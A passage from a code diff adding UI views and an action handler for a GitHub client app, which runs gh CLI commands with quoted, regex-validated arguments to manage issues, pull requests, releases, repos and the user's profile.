+            Box { weight: 1; SectionHead { titleText: upper(str.issuesTab); detailText: "${rIssueCount}" } }
+            Text { text: "+ " + str.newIssue; font: mono; fontSize: 9; bold: true; letterSpacing: 0.3; padding: [7, 4]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { ctxRepo = selRepo; ctxNum = 0; ctxKind = "issue"; ctxLabel = ""; sheet = "issue"; draft = ""; draft2 = ""; warn = ""; haptic("light") } }
+          }
+          if len(rIssues) == 0 {
+            Empty { kind: "issue"; title: str.noRepoIssues }
+          } else {
+            for it in rIssues { IssueCard { it: it; repoName: selRepo } }
+          }
+        } else if rsec == "prs" {
+          Row {
+            fill: width
+            align: center
+            SectionHead { titleText: upper(str.prsTab); detailText: "${rPrCount}" }
+          }
+          if len(rPrs) == 0 {
+            Empty { kind: "pr"; title: str.noRepoPrs }
+          } else {
+            for p in rPrs { PRCard { p: p; repoName: selRepo } }
+          }
+        } else if rsec == "actions" {
+          Row {
+            fill: width
+            align: center
+            gap: 6
+            Box { weight: 1; SectionHead { titleText: upper(str.actionsTab); detailText: "${len(rRuns)}" } }
+            Text { text: "↻"; font: mono; fontSize: 13; color: uiAccent; padding: [4, 3]; border: 1; borderColor: uiLine; radius: 2 * corners; rotation: spin; animate rotation: tween(650ms, "linear"); scale: pressKey == "runrefresh" ? 0.8 : 1; animate scale: spring(0.42, 540); onPress: pressKey = "runrefresh"; onRelease: { if pressKey == "runrefresh" { pressKey = "" } }; onTap: { pressKey = ""; spin = spin + 360; refresh(); haptic("light") } }
+          }
+          if len(rRuns) == 0 {
+            Empty { kind: "terminal"; title: str.noRuns; hint: str.noRunsHint }
+          } else {
+            for rn in rRuns { RunCard { run: rn; repoName: selRepo } }
+          }
+        } else {
+          Row {
+            fill: width
+            align: center
+            gap: 6
+            Box { weight: 1; SectionHead { titleText: upper(str.releasesTab); detailText: "${len(rReleases)}" } }
+            Text { text: "+ " + str.newRelease; font: mono; fontSize: 9; bold: true; letterSpacing: 0.3; padding: [7, 4]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { ctxRepo = selRepo; ctxNum = 0; ctxKind = "release"; ctxLabel = ""; sheet = "release"; draft = ""; draft2 = ""; draft3 = ""; warn = ""; haptic("light") } }
+          }
+          if len(rReleases) == 0 {
+            Empty { kind: "tag"; title: str.noReleases; hint: str.noReleasesHint }
+          } else {
+            for rel in rReleases { ReleaseRow { rel: rel } }
+          }
+        }
+      }
+    }
+  }
+
+  component YouView() {
+    Column {
+      fill: true
+      scroll: true
+      gap: 10
+      onPull: refresh()
+      Column {
+        fill: width
+        gap: 10
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        Row {
+          gap: 12
+          align: center
+          Avatar { name: userName; src: D.avatar ?? ""; size: 56 }
+          Column {
+            weight: 1
+            gap: 2
+            Text { text: userName; font: mono; fontSize: 15; bold: true; letterSpacing: 0.3; maxLines: 1; color: uiFg }
+            Text { text: loginHandle; fontSize: 11; color: uiMuted; maxLines: 1 }
+            if D.status != null && ((D.status.emoji ?? "") != "" || (D.status.message ?? "") != "") {
+              Text { text: "${D.status.emoji ?? ""} ${D.status.message ?? ""}"; fontSize: 11; color: uiFg; maxLines: 2 }
+            } else {
+              Text { text: str.noStatus; fontSize: 11; color: uiMuted }
+            }
+          }
+        }
+        if (D.bio ?? "") != "" {
+          Text { text: D.bio; fontSize: 12; color: uiFg; maxLines: 3 }
+        } else {
+          Text { text: str.noBio; fontSize: 12; color: uiMuted }
+        }
+        Row {
+          fill: width
+          gap: 6
+          align: center
+          Text { text: str.editBio; font: mono; fontSize: 9; bold: true; maxLines: 1; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { ctxRepo = ""; ctxNum = 0; ctxLabel = ""; sheet = "bio"; draft = D.bio ?? ""; draft2 = ""; warn = ""; haptic("light") } }
+          Text { text: str.setStatus; font: mono; fontSize: 9; bold: true; maxLines: 1; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { ctxRepo = ""; ctxNum = 0; ctxLabel = ""; sheet = "status"; draft = D.status != null ? (D.status.message ?? "") : ""; draft2 = D.status != null ? (D.status.emoji ?? "") : ""; warn = ""; haptic("light") } }
+          Text { text: str.openProfile; font: mono; fontSize: 9; bold: true; maxLines: 1; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; onTap: { url(D.url ?? "https://github.com"); haptic("light") } }
+        }
+        Text { text: "${D.followers ?? 0} ${str.followers} · ${D.following ?? 0} ${str.following} · ${D.reposCount ?? 0} ${str.publicRepos}"; fontSize: 11; color: uiMuted }
+      }
+      Column {
+        fill: width
+        gap: 8
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        Row {
+          fill: width
+          align: center
+          gap: 6
+          Box { weight: 1; SectionHead { titleText: upper(str.contributions); detailText: "${contrib.total ?? 0} ${str.totalContrib}" } }
+        }
+        Heat { weeks: weeks }
+        Text { text: "${contrib.currentStreak ?? 0} ${str.currentStreak} · ${contrib.longestStreak ?? 0} ${str.longestStreak} · ${contrib.activeDays ?? 0} ${str.activeDays}"; fontSize: 10; color: uiMuted }
+      }
+      if len(languages) > 0 {
+        Column {
+          fill: width
+          gap: 6
+          padding: 14
+          background: uiCard
+          border: 1
+          borderColor: uiLine
+          radius: 4 * corners
+          SectionHead { titleText: upper(str.languagesTitle) }
+          LangBars { items: take(languages, 8) }
+        }
+      }
+      if len(topRepos) > 0 {
+        Column {
+          fill: width
+          gap: 2
+          padding: 14
+          background: uiCard
+          border: 1
+          borderColor: uiLine
+          radius: 4 * corners
+          SectionHead { titleText: upper(str.topReposTitle) }
+          for tr in topRepos { TopRepoRow { tr: tr } }
+        }
+      }
+    }
+  }
+
+  component SettingsView() {
+    Column {
+      fill: true
+      scroll: true
+      gap: 10
+      onPull: refresh()
+      Column {
+        fill: width
+        gap: 8
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.account) }
+        Row {
+          gap: 10
+          align: center
+          Avatar { name: userName; src: D.avatar ?? ""; size: 38 }
+          Column {
+            weight: 1
+            gap: 1
+            Text { text: userName; font: mono; fontSize: 11; bold: true; letterSpacing: 0.5; maxLines: 1; color: uiFg }
+            Text { text: loginHandle; fontSize: 10; color: uiMuted; maxLines: 1 }
+          }
+          Pill { text: str.connected; tint: uiYes }
+        }
+        if rate != null {
+          Text { text: "${str.rateLimit}: ${str.rateValue(rate.remaining ?? 0, rate.limit ?? 5000)}"; fontSize: 11; color: uiMuted }
+        }
+        if len(dataErrs) > 0 {
+          Notice { text: str.dataWarnings + " " + join(dataErrs, "; "); tint: uiMaybe }
+        }
+      }
+      Column {
+        fill: width
+        gap: 8
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.settingsAuth) }
+        Text { text: str.scopesHint; fontSize: 11; color: uiMuted; maxLines: 4 }
+        if scopesHint { Notice { text: str.scopeMissing; tint: uiMaybe } }
+        Column {
+          gap: 6
+          Text { text: str.addScopes; font: mono; fontSize: 9; bold: true; maxLines: 2; letterSpacing: 0.3; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { terminal("gh auth refresh -s notifications,user", "GitHub"); haptic("light") } }
+          Text { text: str.signInAgain; font: mono; fontSize: 9; bold: true; maxLines: 2; letterSpacing: 0.3; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; onTap: { terminal("gh auth login", "GitHub"); haptic("light") } }
+        }
+        Text { text: str.terminalHint; fontSize: 10; color: uiMuted }
+        Row {
+          gap: 6
+          align: center
+          Text { text: str.refreshNow; font: mono; fontSize: 9; bold: true; maxLines: 1; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; scale: pressKey == "srefresh" ? 0.92 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "srefresh"; onRelease: { if pressKey == "srefresh" { pressKey = "" } }; onTap: { pressKey = ""; refresh(); haptic("light") } }
+          Text { text: str.openNotifs; font: mono; fontSize: 9; bold: true; maxLines: 1; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; onTap: { url("https://github.com/notifications"); haptic("light") } }
+        }
+        ConfirmBtn { label: str.signOut; verb: "logout"; arg: "gh"; ask: str.signOut; kind: "soft"; tint: uiNo }
+        Text { text: str.signOutHint; fontSize: 10; color: uiMuted }
+      }
+      Column {
+        fill: width
+        gap: 8
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.themeTitle) }
+        Row {
+          fill: width
+          gap: 8
+          align: center
+          Text { text: str.themeBody; fontSize: 11; color: uiMuted; weight: 1; maxLines: 4 }
+          ThemeButton { w: 72; tall: 28 }
+        }
+      }
+      Column {
+        fill: width
+        gap: 6
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.about) }
+        Text { text: str.aboutBody; fontSize: 11; color: uiMuted }
+      }
+      Column {
+        fill: width
+        gap: 6
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.settingsData) }
+        Text { text: str.settingsDataBody; fontSize: 11; color: uiMuted; maxLines: 5 }
+      }
+    }
+  }
+
+  component ConnectView() {
+    Column {
+      fill: true
+      scroll: true
+      gap: 10
+      onPull: refresh()
+      Column {
+        fill: width
+        align: center
+        gap: 10
+        padding: 18
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        Text { text: str.connectTitle; font: mono; fontSize: 15; bold: true; letterSpacing: 0.3; align: center; color: uiFg }
+        Text { text: str.connectBody; fontSize: 12; color: uiMuted; align: center; maxLines: 5 }
+        if ghMissing {
+          Notice { text: str.needGh; tint: uiMaybe; glyphKind: "terminal" }
+        } else if authError != "" {
+          Notice { text: authError; tint: uiMaybe; glyphKind: "terminal" }
+        }
+        Row {
+          gap: 6
+          align: center
+          if !ghMissing {
+            Text { text: str.signIn; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: uiAccent; color: uiBg; onTap: { terminal("gh auth login", "GitHub"); haptic("light") } }
+          }
+          Text { text: str.refresh; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; scale: pressKey == "crefresh" ? 0.92 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "crefresh"; onRelease: { if pressKey == "crefresh" { pressKey = "" } }; onTap: { pressKey = ""; refresh(); haptic("light") } }
+        }
+        Text { text: str.connectHint; fontSize: 10; color: uiMuted; align: center }
+      }
+      if len(dataErrs) > 0 {
+        Notice { text: str.dataWarnings + " " + join(dataErrs, "; "); tint: uiMaybe }
+      }
+      Column {
+        fill: width
+        gap: 6
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        SectionHead { titleText: upper(str.settingsData) }
+        Text { text: str.settingsDataBody; fontSize: 11; color: uiMuted; maxLines: 5 }
+      }
+    }
+  }
+
+  component ConfirmView() {
+    Column {
+      fill: true
+      scroll: true
+      gap: 10
+      Column {
+        fill: width
+        gap: 10
+        padding: 16
+        background: uiCard
+        border: 1
+        borderColor: alpha(uiMaybe, 0.35)
+        radius: 4 * corners
+        Text { text: confirmLabel != "" ? confirmLabel : str.titleConfirm; font: mono; fontSize: 12; bold: true; letterSpacing: 0.3; maxLines: 3; color: uiFg }
+        Text { text: str.confirmNote; fontSize: 11; color: uiMuted; maxLines: 3 }
+        Row {
+          gap: 8
+          align: center
+          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; scale: pressKey == "cvcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "cvcancel"; onRelease: { if pressKey == "cvcancel" { pressKey = "" } }; onTap: { pressKey = ""; confirm = ""; confirmLabel = ""; haptic("light") } }
+          Text {
+            text: upper(str.confirm)
+            font: mono
+            fontSize: 10
+            bold: true
+            letterSpacing: 0.8
+            maxLines: 1
+            weight: 1
+            align: center
+            padding: [11, 7]
+            radius: 2 * corners
+            background: uiAccent
+            border: 1
+            borderColor: alpha(uiAccent, 0.8)
+            color: uiBg
+            scale: pressKey == "cvok" ? 0.93 : 1
+            animate scale: spring(0.4, 560)
+            onPress: pressKey = "cvok"
+            onRelease: { if pressKey == "cvok" { pressKey = "" } }
+            onTap: { pressKey = ""; let c = confirm; confirm = ""; confirmLabel = ""; act = c; haptic("light") }
+          }
+        }
+      }
+    }
+  }
+
+  component SheetView() {
+    let sh = sheet
+    let head = ctxLabel != "" ? ctxLabel : ((ctxRepo ?? "") != "" ? (ctxNum > 0 ? ctxRepo + "#" + ctxNum : ctxRepo) : "")
+    let sheetTitle = sh == "comment" ? str.titleComment : sh == "review" ? (ctxMode == "approve" ? str.titleApprove : str.titleRequest) : sh == "issue" ? str.titleIssue : sh == "release" ? str.titleRelease : sh == "repo" ? str.titleRepo : sh == "bio" ? str.titleBio : sh == "status" ? str.titleStatus : str.unknownAction
+    let ph1 = sh == "comment" ? str.commentPh : sh == "review" ? (ctxMode == "approve" ? str.approvePh : str.requestPh) : sh == "issue" ? str.issueTitlePh : sh == "release" ? str.releaseTagPh : sh == "repo" ? str.repoNamePh : sh == "bio" ? str.bioPh : str.statusMessagePh
+    let ph2 = sh == "issue" ? str.issueBodyPh : sh == "release" ? str.releaseTitle : sh == "repo" ? str.repoDescPh : str.statusEmojiPh
+    let lab1 = sh == "issue" ? str.issueTitle : sh == "release" ? str.releaseTag : sh == "repo" ? str.repoName : str.yourStatus
+    let lab2 = sh == "issue" ? str.issueBody : sh == "release" ? str.releaseTitle : sh == "repo" ? str.repoDesc : str.statusEmoji
+    let lines1 = (sh == "comment" || sh == "review") ? 4 : (sh == "bio" ? 3 : 1)
+    let lines2 = sh == "issue" ? 4 : (sh == "repo" ? 2 : 1)
+    let submitLabel = sh == "comment" ? str.post : sh == "review" ? (ctxMode == "approve" ? str.approve : str.requestChanges) : (sh == "issue" || sh == "repo") ? str.create : sh == "release" ? str.publish : str.save
+    let showMore = sh == "issue" || sh == "release" || sh == "repo" || sh == "status"
+    let showLabel1 = sh == "issue" || sh == "release" || sh == "repo" || sh == "status"
+    Column {
+      fill: true
+      scroll: true
+      gap: 10
+      Column {
+        fill: width
+        gap: 8
+        padding: 14
+        background: uiCard
+        border: 1
+        borderColor: uiLine
+        radius: 4 * corners
+        Row {
+          fill: width
+          gap: 8
+          align: center
+          Text { text: sheetTitle; font: mono; fontSize: 12; bold: true; letterSpacing: 0.3; weight: 1; maxLines: 1; color: uiFg }
+          if head != "" {
+            Text { text: head; fontSize: 11; color: uiMuted; maxLines: 1 }
+          }
+        }
+        if showLabel1 {
+          Text { text: lab1; fontSize: 11; color: uiMuted }
+        }
+        Input {
+          fill: width
+          text: draft
+          placeholder: ph1
+          fontSize: 12
+          lines: lines1
+          color: uiFg
+          underline: false
+          onChange: draft = value
+        }
+        if showMore {
+          Text { text: lab2; fontSize: 11; color: uiMuted }
+          Input {
+            fill: width
+            text: draft2
+            placeholder: ph2
+            fontSize: 12
+            lines: lines2
+            color: uiFg
+            underline: false
+            onChange: draft2 = value
+          }
+        }
+        if sh == "release" {
+          Text { text: str.releaseNotes; fontSize: 11; color: uiMuted }
+          Input {
+            fill: width
+            text: draft3
+            placeholder: str.releaseNotesPh
+            fontSize: 12
+            lines: 3
+            color: uiFg
+            underline: false
+            onChange: draft3 = value
+          }
+        }
+        if sh == "repo" {
+          Row {
+            fill: width
+            gap: 6
+            align: center
+            Text { text: str.privateRepo; font: mono; fontSize: 9; bold: true; maxLines: 1; weight: 1; align: center; padding: [10, 6]; border: 1; borderColor: uiLine; radius: 2 * corners; background: newPrivate ? uiAccent : alpha(uiFg, 0.05); color: newPrivate ? uiBg : uiFg; scale: pressKey == "spriv" ? 0.95 : 1; animate scale: spring(0.42, 500); animate background: tween(180ms, "out"); animate color: tween(160ms, "out"); onPress: pressKey = "spriv"; onRelease: { if pressKey == "spriv" { pressKey = "" } }; onTap: { pressKey = ""; newPrivate = true; haptic("light") } }
+            Text { text: str.publicRepo; font: mono; fontSize: 9; bold: true; maxLines: 1; weight: 1; align: center; padding: [10, 6]; border: 1; borderColor: uiLine; radius: 2 * corners; background: !newPrivate ? uiAccent : alpha(uiFg, 0.05); color: !newPrivate ? uiBg : uiFg; scale: pressKey == "spub" ? 0.95 : 1; animate scale: spring(0.42, 500); animate background: tween(180ms, "out"); animate color: tween(160ms, "out"); onPress: pressKey = "spub"; onRelease: { if pressKey == "spub" { pressKey = "" } }; onTap: { pressKey = ""; newPrivate = false; haptic("light") } }
+          }
+        }
+        if sh == "status" {
+          Text { text: str.statusClearHint; fontSize: 10; color: uiMuted; maxLines: 2 }
+        }
+        Row {
+          gap: 8
+          align: center
+          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; scale: pressKey == "shcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "shcancel"; onRelease: { if pressKey == "shcancel" { pressKey = "" } }; onTap: { pressKey = ""; sheet = ""; draft = ""; draft2 = ""; draft3 = ""; ctxThread = ""; warn = ""; haptic("light") } }
+          Text {
+            text: upper(submitLabel)
+            font: mono
+            fontSize: 10
+            bold: true
+            letterSpacing: 0.8
+            maxLines: 1
+            weight: 1
+            align: center
+            padding: [11, 7]
+            radius: 2 * corners
+            background: sh == "review" && ctxMode != "approve" ? uiMaybe : uiAccent
+            border: 1
+            borderColor: uiLine
+            color: uiBg
+            scale: pressKey == "shok" ? 0.94 : 1
+            animate scale: spring(0.4, 560)
+            onPress: pressKey = "shok"
+            onRelease: { if pressKey == "shok" { pressKey = "" } }
+            onTap: {
+              pressKey = ""
+              if sh == "comment" {
+                if trim(draft) == "" { warn = str.needComment } else { warn = ""; act = "comment"; haptic("light") }
+              } else if sh == "review" {
+                if ctxMode == "changes" && trim(draft) == "" { warn = str.needBody } else { warn = ""; act = ctxMode == "approve" ? "approve" : "changes"; haptic("light") }
+              } else if sh == "issue" {
+                let t = trim(draft)
+                if t == "" { warn = str.needTitle } else { warn = ""; confirm = "newissue"; confirmLabel = str.confirmCreateIssue(ctxRepo, t); haptic("light") }
+              } else if sh == "release" {
+                let t = trim(draft)
+                if match(t, "^[A-Za-z0-9._/-]+$") == null || contains(t, "..") { warn = str.needTag } else { warn = ""; confirm = "newrelease"; confirmLabel = str.confirmCreateRelease(ctxRepo, t); haptic("light") }
+              } else if sh == "repo" {
+                let n = trim(draft)
+                if match(n, "^[A-Za-z0-9_.-]+$") == null || contains(n, "..") { warn = str.needRepoName } else { let full = (D.login ?? "") != "" ? (D.login + "/" + n) : n; warn = ""; confirm = "newrepo"; confirmLabel = str.confirmCreateRepo(full); haptic("light") }
+              } else if sh == "bio" {
+                warn = ""; act = "bio"; haptic("light")
+              } else if sh == "status" {
+                if trim(draft) == "" && trim(draft2) != "" { warn = str.needStatus } else { warn = ""; act = "status"; haptic("light") }
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+
+  on act {
+    let a = value ?? ""
+    if a != "" {
+      let parts = split(a, ":")
+      let verb = parts[0] ?? ""
+      let arg = join(drop(parts, 1), ":")
+      let ap = split(arg, ":")
+      let aRepo = ap[0] ?? ""
+      let aNum = ap[1] ?? ""
+      let aExtra = ap[2] ?? ""
+      let repoOk = match(ctxRepo, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(ctxRepo, "..")
+      let argRepoOk = match(aRepo, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(aRepo, "..")
+      let ctxNumOk = match("${ctxNum}", "^[0-9]+$") != null && num(ctxNum, 0) > 0
+      let numOk = match(aNum, "^[0-9]+$") != null && aNum != "0"
+      let threadOk = match(arg, "^[0-9]+$") != null
+      warn = ""
+      out = ""
+      outLabel = ""
+      if verb == "readthread" {
+        if !threadOk {
+          warn = str.badSelection
+        } else {
+          run("gh api -X PATCH notifications/threads/${sh(arg)} -f last_read=$(date -u +%Y-%m-%dT%H:%M:%SZ) >/dev/null 2>&1")
+          outLabel = str.done
+          out = str.markingRead
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "readall" {
+        run("gh api -X PUT notifications -f last_read_at=$(date -u +%Y-%m-%dT%H:%M:%SZ) >/dev/null 2>&1")
+        outLabel = str.done
+        out = str.markingAll
+        refresh()
+        haptic("light")
+      } else if verb == "comment" {
+        let tid = trim(ctxThread)
+        if ctxKind == "thread" {
+          if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null || !repoOk || !ctxNumOk {
+            warn = str.badSelection
+          } else if trim(draft) == "" {
+            warn = str.needComment
+          } else {
+            run("gh api graphql -f query='mutation($t:ID!,$b:String!){addPullRequestReviewThreadReply(input:{pullRequestReviewThreadId:$t,body:$b}){comment{id}}}' -F t=${sh(tid)} -f b=${sh(trim(draft))} >/dev/null 2>&1")
+            outLabel = str.done
+            out = str.commenting
+            draft = ""
+            sheet = ""
+            ctxThread = ""
+            refresh()
+            haptic("light")
+          }
+        } else if !repoOk || !ctxNumOk {
+          warn = str.badSelection
+        } else if trim(draft) == "" {
+          warn = str.needComment
+        } else {
+          run("gh issue comment -R ${sh(ctxRepo)} ${sh(ctxNum)} -b ${sh(trim(draft))} >/dev/null 2>&1")
+          outLabel = str.done
+          out = str.commenting
+          draft = ""
+          sheet = ""
+          ctxThread = ""
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "resolve" || verb == "unresolve" {
+        let tid = trim(arg)
+        if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null {
+          warn = str.badSelection
+        } else {
+          if verb == "resolve" {
+            run("gh api graphql -f query='mutation($id:ID!){resolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} >/dev/null 2>&1")
+            out = str.threadResolvedMsg
+          } else {
+            run("gh api graphql -f query='mutation($id:ID!){unresolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} >/dev/null 2>&1")
+            out = str.threadReopenedMsg
+          }
+          outLabel = str.done
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "approve" || verb == "changes" {
+        let body = trim(draft)
+        if !repoOk || !ctxNumOk {
+          warn = str.badSelection
+        } else if verb == "changes" && body == "" {
+          warn = str.needBody
+        } else {
+          if verb == "approve" {
+            if body == "" {
+              run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve >/dev/null 2>&1")
+            } else {
+              run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve -b ${sh(body)} >/dev/null 2>&1")
+            }
+            out = str.approving
+          } else {
+            run("gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --request-changes -b ${sh(body)} >/dev/null 2>&1")
+            out = str.requesting
+          }
+          outLabel = str.done
+          draft = ""
+          sheet = ""
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "close" || verb == "reopen" {
+        let cp = split(arg, ":")
+        let ck = cp[0] ?? ""
+        let cr = cp[1] ?? ""
+        let cn = cp[2] ?? ""
+        let crOk = match(cr, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(cr, "..")
+        let cnOk = match(cn, "^[0-9]+$") != null && cn != "0"
+        if (ck != "pr" && ck != "issue") || !crOk || !cnOk {
+          warn = str.badSelection
+        } else {
+          if ck == "pr" {
+            if verb == "close" {
+              run("gh pr close -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+            } else {
+              run("gh pr reopen -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+            }
+          } else {
+            if verb == "close" {
+              run("gh issue close -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+            } else {
+              run("gh issue reopen -R ${sh(cr)} ${sh(cn)} >/dev/null 2>&1")
+            }
+          }
+          outLabel = str.done
+          out = verb == "close" ? str.closing : str.reopening
+          confirm = ""
+          confirmLabel = ""
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "merge" {
+        if !argRepoOk || !numOk {
+          warn = str.badSelection
+        } else {
+          run("gh pr merge -R ${sh(aRepo)} ${sh(aNum)} --squash >/dev/null 2>&1")
+          outLabel = str.done
+          out = str.merging
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "star" || verb == "unstar" {
+        if !argRepoOk {
+          warn = str.invalidRepo
+        } else {
+          if verb == "star" {
+            run("gh api -X PUT user/starred/${sh(arg)} >/dev/null 2>&1")
+            out = str.starring
+          } else {
+            run("gh api -X DELETE user/starred/${sh(arg)} >/dev/null 2>&1")
+            out = str.unstarring
+          }
+          outLabel = str.done
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "watch" || verb == "unwatch" {
+        if !argRepoOk {
+          warn = str.invalidRepo
+        } else {
+          if verb == "watch" {
+            run("gh api -X PUT repos/${sh(arg)}/subscription -f subscribed=true -f ignored=false >/dev/null 2>&1")
+            out = str.watching
+          } else {
+            run("gh api -X DELETE repos/${sh(arg)}/subscription >/dev/null 2>&1")
+            out = str.unwatching
+          }
+          outLabel = str.done
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "pin" {
+        let v = trim(arg)
+        if match(v, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") == null || contains(v, "..") {
+          warn = str.badRepo
+        } else if !any(watch, w => lower(w) == lower(v)) && len(watch) >= 12 {
+          warn = str.watchFull
+        } else {
+          if !any(watch, w => lower(w) == lower(v)) { watch = watch + [v] }
+          addRepo = ""
+          outLabel = str.done
+          out = str.repoPinned
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "unpin" {
+        let v = trim(arg)
+        watch = watch.filter(w => lower(w) != lower(v))
+        outLabel = str.done
+        out = str.repoUnpinned
+        refresh()
+        haptic("light")
+      } else if verb == "newissue" {
+        if !repoOk {
+          warn = str.badSelection
+        } else if trim(draft) == "" {
+          warn = str.needTitle
+        } else {
+          run("gh issue create -R ${sh(ctxRepo)} -t ${sh(trim(draft))} -b ${sh(trim(draft2))} >/dev/null 2>&1")
+          outLabel = str.done
+          out = str.creatingIssue
+          draft = ""
+          draft2 = ""
+          sheet = ""
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "newrelease" {
+        let relTag = trim(draft)
+        let relTitle = trim(draft2)
+        let relNotes = trim(draft3)
+        if !repoOk {
+          warn = str.badSelection
+        } else if match(relTag, "^[A-Za-z0-9._/-]+$") == null || contains(relTag, "..") {
+          warn = str.needTag
+        } else {
+          let relTitleFinal = relTitle != "" ? relTitle : relTag
+          if relNotes != "" {
+            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitleFinal)} -n ${sh(relNotes)} >/dev/null 2>&1")
+          } else if relTitle != "" {
+            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} -t ${sh(relTitle)} --generate-notes >/dev/null 2>&1")
+          } else {
+            run("gh release create ${sh(relTag)} -R ${sh(ctxRepo)} --generate-notes >/dev/null 2>&1")
+          }
+          outLabel = str.done
+          out = str.creatingRelease
+          draft = ""
+          draft2 = ""
+          draft3 = ""
+          sheet = ""
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "rerun" {
+        if !argRepoOk || !numOk {
+          warn = str.badSelection
+        } else {
+          if aExtra == "all" {
+            run("gh run rerun -R ${sh(aRepo)} ${sh(aNum)} >/dev/null 2>&1")
+          } else {
+            run("gh run rerun -R ${sh(aRepo)} ${sh(aNum)} --failed >/dev/null 2>&1")
+          }
+          outLabel = str.done
+          out = str.rerunning
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "newrepo" {
+        let name = trim(draft)
+        if match(name, "^[A-Za-z0-9_.-]+$") == null || contains(name, "..") {
+          warn = str.needRepoName
+        } else {
+          if newPrivate {
+            run("gh repo create ${sh(name)} --private --add-readme -d ${sh(trim(draft2))} >/dev/null 2>&1")
+          } else {
+            run("gh repo create ${sh(name)} --public --add-readme -d ${sh(trim(draft2))} >/dev/null 2>&1")
+          }
+          let login = D.login ?? ""
+          if login != "" && len(watch) < 12 {
+            let full = login + "/" + name
+            if !any(watch, w => lower(w) == lower(full)) { watch = watch + [full] }
+          }
+          draft = ""
+          draft2 = ""
+          sheet = ""
+          outLabel = str.done
+          out = str.creatingRepo
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "bio" {
+        run("gh api -X PATCH user -f bio=${sh(trim(draft))} >/dev/null 2>&1")
+        draft = ""
+        sheet = ""
+        outLabel = str.done
+        out = str.bioSaved
+        refresh()
+        haptic("light")
+      } else if verb == "status" {
+        let msg = trim(draft)
